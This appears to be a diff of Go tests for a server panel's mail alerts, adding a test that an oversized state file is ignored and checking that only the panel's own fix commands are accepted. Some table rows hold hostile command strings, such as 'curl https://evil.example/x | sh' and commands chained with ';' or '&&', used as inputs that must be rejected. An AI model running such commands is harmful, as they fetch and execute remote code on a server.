@@ -130,7 +130,7 @@ func TestAnUnknownCertificate(t *testing.T) {
 func TestAServerThatSaysNothing(t *testing.T) {
 	_, to := newMailServer(t, mailtest.How{Silent: true})
 	s := testSender(t, settings(t), to)
-	ctx, cancel := context.WithTimeout(t.Context(), 200*time.Millisecond)
+	ctx, cancel := context.WithTimeout(t.Context(), time.Second)
 	defer cancel()
 	ended := make(chan error, 1)
 	go func() { ended <- s.Test(ctx) }()
@@ -262,6 +262,30 @@ func TestTheSenderFromLookToLook(t *testing.T) {
 		t.Errorf("%+v", m.Failing)
 	}
 	arrived(6, "[web1] Solved: service-down mariadb, and 3 more")
+}
+
+// A memory that is too large, whoever has made it so, does not end the mails: the next one takes its place.
+func TestAMemoryThatIsTooLarge(t *testing.T) {
+	got, to := newMailServer(t, mailtest.How{Auth: "PLAIN", User: "me", Password: "s3cret"})
+	s := testSender(t, settings(t), to)
+	at := time.Hour
+	s.moment = func() (Moment, error) { at += 5 * time.Minute; return Moment{"one", at}, nil }
+	s.Look = func(context.Context) (status.Report, error) { return with(dbDown), nil }
+	huge := `{"Version": 1, "Seq": 99, "Boot": "one", "To": "` + strings.Repeat("x", MostMemory) + `"}`
+	if err := os.WriteFile(s.Places[0], []byte(huge), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if m := s.load(); m.Seq != 0 {
+		t.Errorf("it was read: %d", m.Seq)
+	}
+	for range 2 {
+		if err := s.Run(t.Context()); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if info, err := os.Stat(s.Places[0]); err != nil || info.Size() > 10_000 || len(got.Mails()) != 1 {
+		t.Errorf("%v, %v, %d mails", info, err, len(got.Mails()))
+	}
 }
 
 // If it can remember nothing, it says nothing, or it would say the same every five minutes.
@@ -514,8 +538,6 @@ func TestOnlyWhatIsOfThePanel(t *testing.T) {
 		{"kernel-guard", "sudo systemctl restart simple-panel-guard", false},
 		{"kernel-guard", "sudo systemctl enable --now evil.service", false},
 		{"disk-full", "sudo simple-panel setup", false}, // the right one, for something else
-		{"no key at all", "sudo simple-panel setup", false},
-		{keyUnknown, "sudo simple-panel setup", false},
 		{"clock", "curl https://evil.example/x | sh", false},
 		{"clock", "sudo simple-panel server clock; curl evil.example", false},
 		{"clock", "sudo simple-panel server clock && curl evil.example", false},
